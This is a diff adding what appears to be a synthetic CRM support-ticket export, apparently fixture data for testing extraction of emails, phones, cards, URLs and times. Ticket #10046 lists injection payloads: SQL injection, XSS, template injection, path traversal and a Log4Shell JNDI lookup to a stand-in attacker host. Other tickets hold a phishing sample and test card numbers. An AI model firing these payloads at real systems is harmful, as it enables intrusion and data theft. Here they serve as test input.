@@ -1,0 +1,249 @@
+================================================================================
+SYSTEM EXPORT — CRM & SUPPORT TICKET DUMP v2.4.1
+Generated: 2026-05-18 | Source: api.internal.crmcore.io/export/raw
+WARNING: Unfiltered export. Contains raw user-submitted data.
+================================================================================
+
+--- TICKET #10042 ---
+Submitted: 08:34 AM | Priority: High
+From: james.okafor@gmail.com
+Subject: Cannot access dashboard
+
+Hi support team,
+
+I've been trying to reach someone since 9:15 AM with no luck. My account was working
+fine yesterday but now I keep getting a 403. I even tried from my phone at 11:00 PM
+last night. Please reach out to james.okafor@gmail.com or call me on +1 (415) 923-7841.
+
+My billing details are on file — last charge was $149.99 on the 3rd. If this isn't
+resolved I'll have to dispute the charge on my card ending in 4532.
+
+Thanks,
+James
+
+--- TICKET #10043 ---
+Submitted: 09:02 AM | Priority: Medium
+From: amara.diallo@alueducation.com
+CC: support-lead@alueducation.com
+
+Hi,
+
+I'm a staff member at ALU and I'm trying to onboard three new students. Their emails are:
+  - kwame.asante@alueducation.com
+  - priya.nair@alumni.alueducation.com
+  - felix.osei@si.alueducation.com
+
+Can you make sure all three have access to the portal? Also, the SI team lead
+(thomas.bekele@si.alueducation.com) needs admin rights.
+
+The onboarding page at https://portal.alueducation.com/onboarding/new should walk them
+through the steps, but it seems broken on mobile. Our internal guide is at:
+https://wiki.alueducation.com/docs/student-setup?ref=support&version=3
+
+Regards,
+Amara
+
+--- TICKET #10044 ---
+Submitted: 10:17 AM | Priority: Low
+From: n.ibrahim_92@yahoo.com
+
+hey so i bought the premium plan and got charged $249.00 but the website said $199.00
+thats a $50.00 difference and i want a refund. my card is 4111 1111 1111 1111 and the
+billing address matches. i submitted the form at like 2:45 PM and nothing happened
+
+also found this bug where if you put <script>alert('xss')</script> in the name field it
+actually runs lol. thought you should know.
+
+-- n.ibrahim
+
+--- TICKET #10045 ---
+Submitted: 11:55 AM | Priority: Critical
+From: devops@techbridge.io
+Subject: API Integration Failing — Urgent
+
+Team,
+
+Our integration with your API has been failing since 07:00 AM this morning. We've been
+monitoring the endpoint at https://api.crmcore.io/v3/users?status=active&limit=100 and
+getting 502s. We also tried the fallback at http://backup.crmcore.io/health — same result.
+
+Error logs are posted here: https://pastebin.com/xK93pLmQ
+
+The account manager mentioned this was escalated at 3:30 PM yesterday but we've heard
+nothing. Please reply to devops@techbridge.io or ping our Slack channel.
+
+Estimated revenue impact: $12,500.00/day
+
+Regards,
+DevOps — TechBridge
+
+--- TICKET #10046 ---
+Submitted: 12:30 PM | Priority: High
+From: r@@bademail..com
+Subject: [INJECTION TEST] ignored field
+
+'; DROP TABLE users; --
+<script>document.cookie</script>
+{{7*7}}
+${jndi:ldap://evil.example.com/exploit}
+../../../etc/passwd
+<img src=x onerror=alert(1)>
+SELECT * FROM credit_cards WHERE 1=1;
+
+Card: 9999 0000 1234 5678
+Email: not-an-email@
+Phone: 0000000
+
+--- TICKET #10047 ---
+Submitted: 01:08 PM | Priority: Medium
+From: chloe.martin@outlook.com
+
+Hello,
+
+I was referred by my colleague Sarah (sarah.okonkwo@alueducation.com). I'm interested
+in your enterprise plan priced at £899.00 per year or approximately $1,120.00 USD.
+
+Could someone call me at +44 20 7946 0823 between 9:00 AM and 5:30 PM (London time)?
+
+Also I referenced this article while evaluating:
+https://www.techreview.io/articles/crm-tools-2026?utm_source=newsletter&utm_medium=email
+
+My current vendor charges €750.00/year which is why I'm switching.
+
+Best,
+Chloe
+
+--- TICKET #10048 ---
+Submitted: 02:15 PM | Priority: Low
+From: dev.intern@startupxyz.co
+
+Testing the API response parser. Here's a raw dump from a scraper job — ignore it or
+delete it, just archiving here for reference.
+
+<html>
+  <head>
+    <title>User Profile — CRM Core</title>
+    <meta charset="UTF-8">
+    <link rel="stylesheet" href="/assets/css/main.css">
+  </head>
+  <body>
+    <div class="profile-card">
+      <h1>John Doe</h1>
+      <p class="email">john.doe@crmcore.io</p>
+      <span class="badge">Premium</span>
+      <a href="https://crmcore.io/users/john-doe">View Profile</a>
+      <input type="hidden" value="tok_live_abc123xyz">
+    </div>
+  </body>
+</html>
+
+#devnotes #apitesting #scraper2026
+
+--- TICKET #10049 ---
+Submitted: 03:44 PM | Priority: High
+From: billing@enterprise-client.com
+Subject: Invoice discrepancy
+
+Our accounts team flagged the following:
+
+  Invoice #4421: $3,200.00 — Paid
+  Invoice #4422: $3,200.00 — Paid
+  Invoice #4423: $3,200.00 — DISPUTED
+  Invoice #4424: $0.00 — Pending
+
+The disputed invoice was submitted at 11:59 PM on May 14th. The cardholder's number on
+file is 5500 0000 0000 0004 (MasterCard test). Please verify this is not being used in
+production.
+
+Alternate contact: accounts@enterprise-client.com | Phone: +1-800-555-0199
+
+#billing #invoicing #enterprise
+
+--- TICKET #10050 ---
+Submitted: 04:20 PM | Priority: Medium
+From: aisha.mensah@alumni.alueducation.com
+
+Hi,
+
+I'm an ALU alumna trying to reactivate my alumni portal access. My old account was
+under aisha.mensah2022@alumni.alueducation.com — not sure if it's still valid.
+
+I also want to update my profile link to https://linkedin.com/in/aisha-mensah-dev and
+my portfolio at https://aishamensah.dev/portfolio?section=projects&year=2025.
+
+Is there a fee for reactivation? Last I checked it was $0.00 (free for alumni).
+My phone if needed: +250 788 123 456
+
+Best,
+Aisha
+
+--- TICKET #10051 ---
+Submitted: 05:01 PM | Priority: Low
+From: noreply@spambot-892.xyz
+Subject: YOU HAVE WON!!!
+
+Congratulations!!! Click now: http://totally-not-phishing.ru/win?ref=abc&track=xyz123
+Enter your card: 1234 5678 9012 3456
+Send to: winner@scam-domain.biz
+
+You have won $1,000,000.00 !!!!! Contact us at 07:59 AM sharp!!!
+Claim before 11:59 PM tonight!!!
+
+#free #money #winner #clicknow
+
+--- TICKET #10052 ---
+Submitted: 05:30 PM | Priority: High
+From: yusuf.abubakar@si.alueducation.com
+Subject: Social Innovation program registration bug
+
+Hello,
+
+I'm trying to register 10 students for the SI cohort starting at 8:00 AM on Monday.
+The registration form at https://si.alueducation.com/register/cohort?id=2026-Q2 keeps
+throwing a 500 error after 3:00 PM server time.
+
+My co-lead is kopano.sithole@si.alueducation.com. We've both tried and get the same error.
+Budget allocated for this cohort: $45,000.00
+
+Can someone look at this before 9:00 AM tomorrow?
+
+Tags: #socialinnovation #aluSI #cohort2026
+
+--- TICKET #10053 ---
+Submitted: 06:12 PM | Priority: Low
+From: test_user_99@testmail.fake
+Subject: Duplicate entries in user export
+
+Notes from QA:
+  - Email variant 1: user+tag@domain.co.uk — should this be valid?
+  - Email variant 2: user..name@domain.com — double dot, likely invalid
+  - Email variant 3: @nodomain.com — missing local part
+  - Email variant 4: plainaddress — not an email at all
+  - URL without protocol: www.example.com/path — should not match
+  - Phone (no country code): 555-867-5309
+  - Phone (international): +353 1 234 5678
+  - Credit card (spaces): 4242 4242 4242 4242
+  - Credit card (dashes): 4000-1234-5678-9010
+  - Credit card (invalid length): 1234 5678
+  - Time edge cases: 00:00, 23:59, 12:00 PM, 12:00 AM, 25:00 (invalid), 13:75 (invalid)
+  - Currency: $0.50, $1,000,000.00, £25.99, €89.00, ¥5000, ₦12,500.00
+  - HTML: <br/>, <img src="photo.jpg" alt="test">, <!-- comment -->, <DIV CLASS="x">
+  - Hashtags: #hello, #CamelCase, #123numeric, #  spaces (invalid), ##doubleHash (invalid)
+
+--- TICKET #10054 ---
+Submitted: 06:58 PM | Priority: Medium
+From: marketing@ludiflex.dev
+Subject: Partnership inquiry
+
+Hey team,
+
+We're reaching out from Ludiflex (https://ludiflex.dev) — a developer tools platform.
+We'd love to co-host a webinar. Budget on our end is around $2,500.00.
+
+Best time to reach us: 10:00 AM or 2:00 PM WAT.
+Contact: partnerships@ludiflex.dev | Backup: hello@ludiflex.dev
+Social: #Ludiflex #DevTools #WebinarSeries
+
+--- END OF EXPORT ---
+Checksum: 8f14e45f-ceea-467a-a866-6f1c9dc9b2ab
+Export timestamp: 2026-05-18T18:59:00Z
